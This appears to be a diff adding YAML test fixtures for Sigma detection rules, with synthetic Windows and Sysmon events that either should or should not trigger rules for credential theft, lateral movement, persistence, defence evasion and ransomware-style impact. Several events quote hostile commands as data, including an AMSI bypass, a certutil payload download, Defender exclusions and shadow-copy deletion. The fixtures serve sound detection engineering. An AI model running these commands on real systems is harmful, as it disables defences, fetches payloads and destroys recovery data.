@@ -1,0 +1,735 @@
+# Detection-logic fixtures. Each case is evaluated by scripts/sigma_match.py against the
+# Sigma rule whose file stem is given in `rule`. `expected` is "match" or "no_match".
+# Events are synthetic lab samples shaped like Sysmon / Windows Security / PowerShell
+# events forwarded to Splunk or Sentinel. They are NOT captured incident data.
+
+cases:
+  # ---------------------------------------------------------------- credential-access
+  - name: kerberoasting_rc4_user_spn
+    rule: kerberoasting_rc4_tgs
+    expected: match
+    event:
+      EventID: 4769
+      TicketEncryptionType: '0x17'
+      ServiceName: 'MSSQLSvc/sql01.adlab.local:1433'
+      TargetUserName: 'labuser'
+  - name: kerberoasting_machine_account_filtered
+    rule: kerberoasting_rc4_tgs
+    expected: no_match
+    event:
+      EventID: 4769
+      TicketEncryptionType: '0x17'
+      ServiceName: 'WS01$'
+      TargetUserName: 'WS01$'
+  - name: kerberoasting_krbtgt_filtered
+    rule: kerberoasting_rc4_tgs
+    expected: no_match
+    event:
+      EventID: 4769
+      TicketEncryptionType: '0x17'
+      ServiceName: 'krbtgt'
+      TargetUserName: 'labuser'
+  - name: kerberoasting_aes_ticket_ignored
+    rule: kerberoasting_rc4_tgs
+    expected: no_match
+    event:
+      EventID: 4769
+      TicketEncryptionType: '0x12'
+      ServiceName: 'MSSQLSvc/sql01.adlab.local:1433'
+      TargetUserName: 'labuser'
+
+  - name: asrep_preauth_disabled
+    rule: asrep_roasting_preauth_disabled
+    expected: match
+    event:
+      EventID: 4768
+      PreAuthType: '0'
+      TargetUserName: 'labuser'
+  - name: asrep_preauth_enabled_ignored
+    rule: asrep_roasting_preauth_disabled
+    expected: no_match
+    event:
+      EventID: 4768
+      PreAuthType: '2'
+      TargetUserName: 'labuser'
+  - name: asrep_machine_account_filtered
+    rule: asrep_roasting_preauth_disabled
+    expected: no_match
+    event:
+      EventID: 4768
+      PreAuthType: '0'
+      TargetUserName: 'WS01$'
+
+  - name: dcsync_get_changes
+    rule: dcsync_directory_replication
+    expected: match
+    event:
+      EventID: 4662
+      SubjectUserName: 'labuser'
+      Properties: 'Replicating Directory Changes All {1131f6ad-9c07-11d1-f79f-00c04fc2dcd2}'
+  - name: dcsync_machine_account_filtered
+    rule: dcsync_directory_replication
+    expected: no_match
+    event:
+      EventID: 4662
+      SubjectUserName: 'DC01$'
+      Properties: 'Replicating Directory Changes All {1131f6ad-9c07-11d1-f79f-00c04fc2dcd2}'
+  - name: dcsync_unrelated_property
+    rule: dcsync_directory_replication
+    expected: no_match
+    event:
+      EventID: 4662
+      SubjectUserName: 'labuser'
+      Properties: '{1131f6ab-9c07-11d1-f79f-00c04fc2dcd2}'
+
+  - name: lsass_access_mimikatz
+    rule: lsass_memory_access
+    expected: match
+    event:
+      EventID: 10
+      TargetImage: 'C:\Windows\System32\lsass.exe'
+      GrantedAccess: '0x1010'
+      SourceImage: 'C:\Tools\mimikatz.exe'
+  - name: lsass_access_full_rights
+    rule: lsass_memory_access
+    expected: match
+    event:
+      EventID: 10
+      TargetImage: 'C:\Windows\System32\lsass.exe'
+      GrantedAccess: '0x1fffff'
+      SourceImage: 'C:\Users\Public\adlab-inject.exe'
+  - name: lsass_access_defender_filtered
+    rule: lsass_memory_access
+    expected: no_match
+    event:
+      EventID: 10
+      TargetImage: 'C:\Windows\System32\lsass.exe'
+      GrantedAccess: '0x1410'
+      SourceImage: 'C:\ProgramData\Microsoft\Windows Defender\Platform\4.18\MsMpEng.exe'
+  - name: lsass_access_low_rights_ignored
+    rule: lsass_memory_access
+    expected: no_match
+    event:
+      EventID: 10
+      TargetImage: 'C:\Windows\System32\lsass.exe'
+      GrantedAccess: '0x1400'
+      SourceImage: 'C:\Tools\procmon.exe'
+  - name: lsass_access_other_target_ignored
+    rule: lsass_memory_access
+    expected: no_match
+    event:
+      EventID: 10
+      TargetImage: 'C:\Windows\System32\svchost.exe'
+      GrantedAccess: '0x1fffff'
+      SourceImage: 'C:\Users\Public\adlab-inject.exe'
+
+  - name: lockout_user_account
+    rule: account_lockout_bruteforce
+    expected: match
+    event:
+      EventID: 4740
+      TargetUserName: 'labuser'
+      TargetDomainName: 'ADLAB'
+  - name: lockout_machine_account_filtered
+    rule: account_lockout_bruteforce
+    expected: no_match
+    event:
+      EventID: 4740
+      TargetUserName: 'WS01$'
+      TargetDomainName: 'ADLAB'
+
+  # ---------------------------------------------------------------- lateral-movement
+  - name: pass_the_hash_ntlm_type3
+    rule: pass_the_hash_ntlm_logon
+    expected: match
+    event:
+      EventID: 4624
+      LogonType: 3
+      AuthenticationPackageName: 'NTLM'
+      LogonProcessName: 'NtLmSsp'
+      KeyLength: 0
+      TargetUserName: 'labuser'
+      IpAddress: '10.10.10.50'
+  - name: pth_with_session_key_ignored
+    rule: pass_the_hash_ntlm_logon
+    expected: no_match
+    event:
+      EventID: 4624
+      LogonType: 3
+      AuthenticationPackageName: 'NTLM'
+      LogonProcessName: 'NtLmSsp'
+      KeyLength: 128
+      TargetUserName: 'labuser'
+  - name: pth_kerberos_logon_ignored
+    rule: pass_the_hash_ntlm_logon
+    expected: no_match
+    event:
+      EventID: 4624
+      LogonType: 3
+      AuthenticationPackageName: 'Kerberos'
+      LogonProcessName: 'Kerberos'
+      KeyLength: 0
+      TargetUserName: 'labuser'
+  - name: pth_machine_account_filtered
+    rule: pass_the_hash_ntlm_logon
+    expected: no_match
+    event:
+      EventID: 4624
+      LogonType: 3
+      AuthenticationPackageName: 'NTLM'
+      LogonProcessName: 'NtLmSsp'
+      KeyLength: 0
+      TargetUserName: 'WS01$'
+
+  - name: pass_the_ticket_seclogo_type9
+    rule: pass_the_ticket_seclogo_logon
+    expected: match
+    event:
+      EventID: 4624
+      LogonType: 9
+      LogonProcessName: 'seclogo'
+      TargetUserName: 'labuser'
+  - name: ptt_normal_interactive_logon_ignored
+    rule: pass_the_ticket_seclogo_logon
+    expected: no_match
+    event:
+      EventID: 4624
+      LogonType: 9
+      LogonProcessName: 'User32'
+      TargetUserName: 'labuser'
+  - name: ptt_network_logon_ignored
+    rule: pass_the_ticket_seclogo_logon
+    expected: no_match
+    event:
+      EventID: 4624
+      LogonType: 3
+      LogonProcessName: 'seclogo'
+      TargetUserName: 'labuser'
+
+  - name: smb_admin_share_access
+    rule: smb_admin_share_access
+    expected: match
+    event:
+      EventID: 5140
+      ShareName: '\\*\ADMIN$'
+      SubjectUserName: 'labuser'
+  - name: smb_c_share_access
+    rule: smb_admin_share_access
+    expected: match
+    event:
+      EventID: 5140
+      ShareName: '\\*\C$'
+      SubjectUserName: 'labuser'
+  - name: smb_ipc_share_ignored
+    rule: smb_admin_share_access
+    expected: no_match
+    event:
+      EventID: 5140
+      ShareName: '\\*\IPC$'
+      SubjectUserName: 'labuser'
+  - name: smb_machine_account_filtered
+    rule: smb_admin_share_access
+    expected: no_match
+    event:
+      EventID: 5140
+      ShareName: '\\*\ADMIN$'
+      SubjectUserName: 'WS01$'
+
+  - name: winrm_wsmprovhost_spawns_powershell
+    rule: winrm_lateral_movement_wsmprovhost
+    expected: match
+    event:
+      ParentImage: 'C:\Windows\System32\wsmprovhost.exe'
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      CommandLine: 'powershell.exe -NoProfile -NonInteractive -Command whoami'
+  - name: winrm_explorer_spawns_powershell_ignored
+    rule: winrm_lateral_movement_wsmprovhost
+    expected: no_match
+    event:
+      ParentImage: 'C:\Windows\explorer.exe'
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+  - name: winrm_benign_child_ignored
+    rule: winrm_lateral_movement_wsmprovhost
+    expected: no_match
+    event:
+      ParentImage: 'C:\Windows\System32\wsmprovhost.exe'
+      Image: 'C:\Windows\System32\svchost.exe'
+
+  - name: psexec_service_installed
+    rule: psexec_service_installation
+    expected: match
+    event:
+      EventID: 7045
+      ServiceName: 'PSEXESVC'
+      ImagePath: '%SystemRoot%\PSEXESVC.exe'
+  - name: psexec_binary_from_admin_share
+    rule: psexec_service_installation
+    expected: match
+    event:
+      EventID: 7045
+      ServiceName: 'adlabsvc'
+      ImagePath: '\\WS01\ADMIN$\tmp\svc.exe'
+  - name: psexec_legitimate_service_ignored
+    rule: psexec_service_installation
+    expected: no_match
+    event:
+      EventID: 7045
+      ServiceName: 'Spooler'
+      ImagePath: 'C:\Windows\System32\spoolsv.exe'
+  - name: psexec_wrong_event_ignored
+    rule: psexec_service_installation
+    expected: no_match
+    event:
+      EventID: 4697
+      ServiceName: 'PSEXESVC'
+      ImagePath: '%SystemRoot%\PSEXESVC.exe'
+
+  # ---------------------------------------------------------------- persistence
+  - name: service_from_public_directory
+    rule: suspicious_service_creation_user_writable_path
+    expected: match
+    event:
+      EventID: 7045
+      ServiceName: 'ADLABSvc'
+      ImagePath: 'C:\Users\Public\adlab-svc.exe'
+  - name: service_from_windows_temp
+    rule: suspicious_service_creation_user_writable_path
+    expected: match
+    event:
+      EventID: 7045
+      ServiceName: 'ADLABSvc'
+      ImagePath: 'C:\Windows\Temp\adlab-svc.exe'
+  - name: service_from_program_files_ignored
+    rule: suspicious_service_creation_user_writable_path
+    expected: no_match
+    event:
+      EventID: 7045
+      ServiceName: 'ADLABAgent'
+      ImagePath: 'C:\Program Files\ADLAB\agent.exe'
+
+  - name: schtasks_create
+    rule: scheduled_task_creation_schtasks
+    expected: match
+    event:
+      Image: 'C:\Windows\System32\schtasks.exe'
+      CommandLine: 'schtasks /create /tn "ADLAB-Update" /tr "powershell.exe -File C:\Users\Public\adlab.ps1" /sc onlogon /ru SYSTEM /f'
+  - name: schtasks_query_ignored
+    rule: scheduled_task_creation_schtasks
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\schtasks.exe'
+      CommandLine: 'schtasks /query /tn "ADLAB-Update" /v /fo list'
+  - name: schtasks_wrong_parent_ignored
+    rule: scheduled_task_creation_schtasks
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'cmd /c schtasks /create /tn "ADLAB-Update" /tr whoami.exe /sc onlogon'
+
+  - name: acl_modified_by_user
+    rule: domain_acl_modification
+    expected: match
+    event:
+      EventID: 5136
+      AttributeLDAPDisplayName: 'nTSecurityDescriptor'
+      OperationType: '%%14674'
+      SubjectUserName: 'labuser'
+      ObjectDN: 'DC=adlab,DC=local'
+  - name: acl_modified_by_machine_filtered
+    rule: domain_acl_modification
+    expected: no_match
+    event:
+      EventID: 5136
+      AttributeLDAPDisplayName: 'nTSecurityDescriptor'
+      OperationType: '%%14674'
+      SubjectUserName: 'DC01$'
+  - name: acl_value_deleted_ignored
+    rule: domain_acl_modification
+    expected: no_match
+    event:
+      EventID: 5136
+      AttributeLDAPDisplayName: 'nTSecurityDescriptor'
+      OperationType: '%%14675'
+      SubjectUserName: 'labuser'
+
+  - name: new_user_account_created
+    rule: new_domain_account_created
+    expected: match
+    event:
+      EventID: 4720
+      TargetUserName: 'adlab-backdoor'
+      SubjectUserName: 'Administrator'
+  - name: new_machine_account_filtered
+    rule: new_domain_account_created
+    expected: no_match
+    event:
+      EventID: 4720
+      TargetUserName: 'WS02$'
+      SubjectUserName: 'DC01$'
+
+  - name: web_shell_aspx_in_iis
+    rule: web_shell_drop_in_web_root
+    expected: match
+    event:
+      EventID: 11
+      TargetFilename: 'C:\inetpub\wwwroot\adlab-status.aspx'
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+  - name: web_shell_php_in_htdocs
+    rule: web_shell_drop_in_web_root
+    expected: match
+    event:
+      EventID: 11
+      TargetFilename: 'C:\xampp\htdocs\uploads\adlab.php'
+  - name: web_root_config_file_ignored
+    rule: web_shell_drop_in_web_root
+    expected: no_match
+    event:
+      EventID: 11
+      TargetFilename: 'C:\inetpub\wwwroot\web.config'
+  - name: script_outside_web_root_ignored
+    rule: web_shell_drop_in_web_root
+    expected: no_match
+    event:
+      EventID: 11
+      TargetFilename: 'C:\Users\Public\adlab-status.aspx'
+
+  # ---------------------------------------------------------------- privilege-escalation
+  - name: domain_admins_member_added
+    rule: privileged_group_member_added
+    expected: match
+    event:
+      EventID: 4728
+      GroupName: 'Domain Admins'
+      MemberName: 'adlab-backdoor'
+      SubjectUserName: 'Administrator'
+  - name: local_administrators_member_added
+    rule: privileged_group_member_added
+    expected: match
+    event:
+      EventID: 4732
+      GroupName: 'Administrators'
+      MemberName: 'labuser'
+  - name: non_privileged_group_ignored
+    rule: privileged_group_member_added
+    expected: no_match
+    event:
+      EventID: 4728
+      GroupName: 'Sales Team'
+      MemberName: 'labuser'
+  - name: krbtgt_member_filtered
+    rule: privileged_group_member_added
+    expected: no_match
+    event:
+      EventID: 4728
+      GroupName: 'Domain Admins'
+      MemberName: 'krbtgt'
+  - name: privileged_group_wrong_event_ignored
+    rule: privileged_group_member_added
+    expected: no_match
+    event:
+      EventID: 4720
+      GroupName: 'Domain Admins'
+      MemberName: 'adlab-backdoor'
+
+  - name: gpo_version_changed
+    rule: gpo_modification
+    expected: match
+    event:
+      EventID: 5136
+      ObjectClass: 'groupPolicyContainer'
+      AttributeLDAPDisplayName: 'versionNumber'
+      SubjectUserName: 'labuser'
+  - name: gpo_user_object_ignored
+    rule: gpo_modification
+    expected: no_match
+    event:
+      EventID: 5136
+      ObjectClass: 'user'
+      AttributeLDAPDisplayName: 'versionNumber'
+  - name: gpo_other_attribute_ignored
+    rule: gpo_modification
+    expected: no_match
+    event:
+      EventID: 5136
+      ObjectClass: 'groupPolicyContainer'
+      AttributeLDAPDisplayName: 'displayName'
+
+  # ---------------------------------------------------------------- defense-impairment + stealth
+  - name: encoded_powershell_long_parameter
+    rule: powershell_encoded_command
+    expected: match
+    event:
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      CommandLine: 'powershell.exe -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQ=='
+  - name: encoded_pwsh_short_parameter
+    rule: powershell_encoded_command
+    expected: match
+    event:
+      Image: 'C:\Program Files\PowerShell\7\pwsh.exe'
+      CommandLine: 'pwsh -enc SQBFAFgA'
+  - name: plain_powershell_file_ignored
+    rule: powershell_encoded_command
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      CommandLine: 'powershell.exe -NoProfile -File C:\Tools\enum.ps1'
+  - name: encoded_argument_on_other_binary_ignored
+    rule: powershell_encoded_command
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'cmd /c echo -enc '
+
+  - name: amsi_bypass_script_block
+    rule: amsi_bypass_scriptblock
+    expected: match
+    event:
+      EventID: 4104
+      ScriptBlockText: '[Ref].Assembly.GetType("System.Management.Automation.AmsiUtils").GetField("amsiInitFailed","NonPublic,Static").SetValue($null,$true)'
+  - name: benign_script_block_ignored
+    rule: amsi_bypass_scriptblock
+    expected: no_match
+    event:
+      EventID: 4104
+      ScriptBlockText: 'Get-Process | Where-Object { $_.CPU -gt 10 } | Sort-Object CPU'
+  - name: amsi_text_wrong_event_ignored
+    rule: amsi_bypass_scriptblock
+    expected: no_match
+    event:
+      EventID: 4103
+      ScriptBlockText: 'AmsiScanBuffer'
+
+  - name: defender_exclusion_powershell
+    rule: defender_exclusion_added
+    expected: match
+    event:
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      CommandLine: 'powershell.exe -Command Add-MpPreference -ExclusionPath C:\Users\Public'
+  - name: defender_exclusion_registry
+    rule: defender_exclusion_added
+    expected: match
+    event:
+      Image: 'C:\Windows\System32\reg.exe'
+      CommandLine: 'reg add "HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths" /v C:\Users\Public /t REG_SZ /d "" /f'
+  - name: defender_setting_without_exclusion_ignored
+    rule: defender_exclusion_added
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      CommandLine: 'powershell.exe -Command Add-MpPreference -MAPSReporting Advanced'
+  - name: unrelated_registry_exclusion_ignored
+    rule: defender_exclusion_added
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\reg.exe'
+      CommandLine: 'reg add "HKLM\SOFTWARE\Contoso\Exclusions" /v Backup /t REG_SZ /d C:\Backup /f'
+
+  - name: remote_thread_from_public
+    rule: remote_thread_from_user_writable_path
+    expected: match
+    event:
+      EventID: 8
+      SourceImage: 'C:\Users\Public\adlab-inject.exe'
+      TargetImage: 'C:\Windows\explorer.exe'
+  - name: remote_thread_from_appdata_temp
+    rule: remote_thread_from_user_writable_path
+    expected: match
+    event:
+      EventID: 8
+      SourceImage: 'C:\Users\labuser\AppData\Local\Temp\adlab-loader.exe'
+      TargetImage: 'C:\Windows\System32\notepad.exe'
+  - name: remote_thread_from_program_files_ignored
+    rule: remote_thread_from_user_writable_path
+    expected: no_match
+    event:
+      EventID: 8
+      SourceImage: 'C:\Program Files\ADLAB\agent.exe'
+      TargetImage: 'C:\Windows\System32\notepad.exe'
+
+  - name: security_log_cleared
+    rule: event_log_cleared
+    expected: match
+    event:
+      EventID: 1102
+      SubjectUserName: 'labuser'
+  - name: other_security_event_ignored
+    rule: event_log_cleared
+    expected: no_match
+    event:
+      EventID: 4688
+      NewProcessName: 'C:\Windows\System32\cmd.exe'
+
+  # ---------------------------------------------------------------- execution
+  - name: winword_spawns_cmd
+    rule: office_spawns_shell
+    expected: match
+    event:
+      ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
+      Image: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'cmd.exe /c echo %TIME% > C:\Users\Public\adlab-macro.txt'
+  - name: outlook_spawns_powershell
+    rule: office_spawns_shell
+    expected: match
+    event:
+      ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\outlook.exe'
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+  - name: explorer_spawns_cmd_ignored
+    rule: office_spawns_shell
+    expected: no_match
+    event:
+      ParentImage: 'C:\Windows\explorer.exe'
+      Image: 'C:\Windows\System32\cmd.exe'
+  - name: office_spawns_office_ignored
+    rule: office_spawns_shell
+    expected: no_match
+    event:
+      ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\winword.exe'
+      Image: 'C:\Program Files\Microsoft Office\root\Office16\excel.exe'
+
+  - name: wmic_remote_process_call_create
+    rule: wmic_remote_process_creation
+    expected: match
+    event:
+      Image: 'C:\Windows\System32\wbem\wmic.exe'
+      CommandLine: 'wmic /node:WS01.adlab.local process call create "cmd.exe /c whoami > C:\Temp\wmic.txt"'
+  - name: wmic_local_process_list_ignored
+    rule: wmic_remote_process_creation
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\wbem\wmic.exe'
+      CommandLine: 'wmic process get name,processid'
+  - name: wmic_remote_os_query_ignored
+    rule: wmic_remote_process_creation
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\wbem\wmic.exe'
+      CommandLine: 'wmic /node:WS01.adlab.local os get caption'
+
+  # ---------------------------------------------------------------- command-and-control
+  - name: certutil_urlcache_download
+    rule: certutil_download_or_decode
+    expected: match
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil.exe -urlcache -split -f http://10.10.10.50/adlab-payload.exe C:\Users\Public\adlab-payload.exe'
+  - name: certutil_decode
+    rule: certutil_download_or_decode
+    expected: match
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil.exe -decode C:\Users\Public\adlab-payload.b64 C:\Users\Public\adlab-payload.exe'
+  - name: certutil_dump_certificate_ignored
+    rule: certutil_download_or_decode
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil.exe -dump C:\Temp\adlab.cer'
+  - name: certutil_args_on_other_binary_ignored
+    rule: certutil_download_or_decode
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'cmd /c echo certutil -urlcache -split -f http://10.10.10.50/x.exe'
+
+  - name: cobalt_strike_msagent_pipe
+    rule: cobalt_strike_named_pipe
+    expected: match
+    event:
+      EventID: 17
+      PipeName: '\msagent_1234'
+      Image: 'C:\Users\Public\adlab-beacon.exe'
+  - name: cobalt_strike_postex_ssh_pipe
+    rule: cobalt_strike_named_pipe
+    expected: match
+    event:
+      EventID: 17
+      PipeName: '\postex_ssh_5678'
+  - name: windows_lsarpc_pipe_ignored
+    rule: cobalt_strike_named_pipe
+    expected: no_match
+    event:
+      EventID: 17
+      PipeName: '\lsarpc'
+  - name: pipe_connect_event_ignored
+    rule: cobalt_strike_named_pipe
+    expected: no_match
+    event:
+      EventID: 18
+      PipeName: '\msagent_1234'
+
+  # ---------------------------------------------------------------- discovery
+  - name: sharphound_executed
+    rule: bloodhound_collection
+    expected: match
+    event:
+      Image: 'C:\Tools\SharpHound.exe'
+      CommandLine: 'SharpHound.exe -c All --zipfilename adlab_collection.zip'
+  - name: invoke_bloodhound_powershell
+    rule: bloodhound_collection
+    expected: match
+    event:
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      CommandLine: 'powershell.exe -NoProfile -Command "Invoke-BloodHound -CollectionMethod All"'
+  - name: unrelated_command_ignored
+    rule: bloodhound_collection
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\notepad.exe'
+      CommandLine: 'notepad.exe C:\Users\Public\notes.txt'
+
+  - name: net_group_domain_admins
+    rule: domain_account_discovery_net
+    expected: match
+    event:
+      Image: 'C:\Windows\System32\net.exe'
+      CommandLine: 'net group "Domain Admins" /domain'
+  - name: net1_user_domain
+    rule: domain_account_discovery_net
+    expected: match
+    event:
+      Image: 'C:\Windows\System32\net1.exe'
+      CommandLine: 'net1 user /domain'
+  - name: net_share_ignored
+    rule: domain_account_discovery_net
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\net.exe'
+      CommandLine: 'net share'
+  - name: net_local_user_add_ignored
+    rule: domain_account_discovery_net
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\net.exe'
+      CommandLine: 'net user labuser /add'
+  - name: net_domain_args_on_wrong_binary_ignored
+    rule: domain_account_discovery_net
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'cmd /c net user /domain'
+
+  # ---------------------------------------------------------------- impact
+  - name: shadow_copies_deleted_quiet
+    rule: shadow_copy_deletion
+    expected: match
+    event:
+      Image: 'C:\Windows\System32\vssadmin.exe'
+      CommandLine: 'vssadmin.exe delete shadows /all /quiet'
+  - name: recovery_disabled_bcdedit
+    rule: shadow_copy_deletion
+    expected: match
+    event:
+      Image: 'C:\Windows\System32\bcdedit.exe'
+      CommandLine: 'bcdedit /set {default} recoveryenabled no'
+  - name: shadow_list_ignored
+    rule: shadow_copy_deletion
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\vssadmin.exe'
+      CommandLine: 'vssadmin list shadows'
+  - name: oldest_shadow_deleted_only_ignored
+    rule: shadow_copy_deletion
+    expected: no_match
+    event:
+      Image: 'C:\Windows\System32\vssadmin.exe'
+      CommandLine: 'vssadmin delete shadows /for=C: /oldest'
